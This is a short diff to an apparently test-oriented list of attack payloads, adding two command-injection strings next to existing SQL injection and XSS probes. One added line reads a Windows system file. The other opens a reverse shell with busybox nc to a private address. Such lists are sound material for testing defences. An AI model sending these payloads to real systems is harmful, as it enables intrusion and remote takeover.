@@ -63,6 +63,8 @@ ATTACKS = [
     ("SQLi", "1' group by 1--"),
     ("SQLi", "name=' or true--"),
     ("XSS", "'-alert(1)-'"),
+    ("CmdI", "&& type c:\\boot.ini"),
+    ("CmdI", "; busybox nc 10.0.0.1 9001 -e sh"),
     ("SQLi", "1) order by 1--"),
     ("SQLi", "-9684\" order by 1#"),
     ("SQLi", "iif(9229=4158,1,1/0)"),
